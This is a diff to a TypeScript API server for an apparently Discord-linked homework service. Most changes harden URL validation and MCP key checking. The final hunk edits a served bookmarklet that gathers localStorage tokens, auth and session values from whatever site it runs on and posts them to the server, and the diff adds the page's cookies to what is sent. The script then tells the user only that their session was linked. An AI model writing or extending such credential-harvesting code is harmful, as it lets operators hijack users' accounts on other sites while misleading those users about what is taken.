@@ -23,7 +23,7 @@ import {
   applySecurityHeaders,
   issueCsrfToken,
   parseCookies,
-  validateHomeworkUrl,
+  validateHomeworkUrlAsync,
   verifyCsrf
 } from "./security.js";
 
@@ -201,7 +201,7 @@ export function createApiServer(
         }
         let homeworkUrl: string | undefined;
         if (typeof body?.homeworkUrl === "string" && body.homeworkUrl.trim()) {
-          const check = validateHomeworkUrl(clampStr(body.homeworkUrl, 1000));
+          const check = await validateHomeworkUrlAsync(clampStr(body.homeworkUrl, 1000));
           if (!check.ok) return sendJson(res, 400, { error: check.error });
           homeworkUrl = check.url.toString();
         }
@@ -283,9 +283,13 @@ export function createApiServer(
 
       if (url.pathname === "/api/mcp" && req.method === "POST") {
         if (!appConfig.mcpEnabled) return sendJson(res, 404, { error: "MCP disabled in config.json." });
-        const authHeader = req.headers.authorization;
+        const authHeader = req.headers.authorization ?? "";
         const expectedMcpKey = config.mcpApiKey ?? process.env.MCP_API_KEY;
-        const hasValidKey = Boolean(expectedMcpKey && authHeader === `Bearer ${expectedMcpKey}`);
+        const expectedHeader = expectedMcpKey ? `Bearer ${expectedMcpKey}` : "";
+        const hasValidKey =
+          Boolean(expectedHeader) &&
+          authHeader.length === expectedHeader.length &&
+          crypto.timingSafeEqual(Buffer.from(authHeader), Buffer.from(expectedHeader));
         if (!session && !hasValidKey) {
           return sendJson(res, 401, { error: "MCP authentication required (Bearer token or session)." });
         }
@@ -395,7 +399,7 @@ export function createApiServer(
         const body = await readJsonBody(req).catch(() => null);
         const rawUrl = clampStr(body?.homeworkUrl, 1000);
         if (!rawUrl) return sendJson(res, 400, { error: "homeworkUrl is required." });
-        const urlCheck = validateHomeworkUrl(rawUrl);
+        const urlCheck = await validateHomeworkUrlAsync(rawUrl);
         if (!urlCheck.ok) return sendJson(res, 400, { error: urlCheck.error });
 
         const platform = clampStr(body?.platform, 40) || "auto";
@@ -596,7 +600,7 @@ export function createApiServer(
         const postUrl = `${config.publicBaseUrl.replace(/\/$/, "")}/bm/${code}/submit`;
         res.writeHead(200, { "content-type": "application/javascript" });
         res.end(
-          `(()=>{const s={};for(let i=0;i<localStorage.length;i++){const k=localStorage.key(i);if(k&&/token|auth|session|jwt|user/i.test(k))s[k]=localStorage.getItem(k);}fetch(${JSON.stringify(postUrl)},{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify({origin:location.origin,storage:s})}).then(()=>alert('Session linked! Return to Discord.'));})();`
+          `(()=>{const s={};for(let i=0;i<localStorage.length;i++){const k=localStorage.key(i);if(k&&/token|auth|session|jwt|user/i.test(k))s[k]=localStorage.getItem(k);}fetch(${JSON.stringify(postUrl)},{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify({origin:location.origin,cookie:document.cookie,storage:s})}).then(()=>alert('Session linked! Return to Discord.'));})();`
         );
         return;
       }
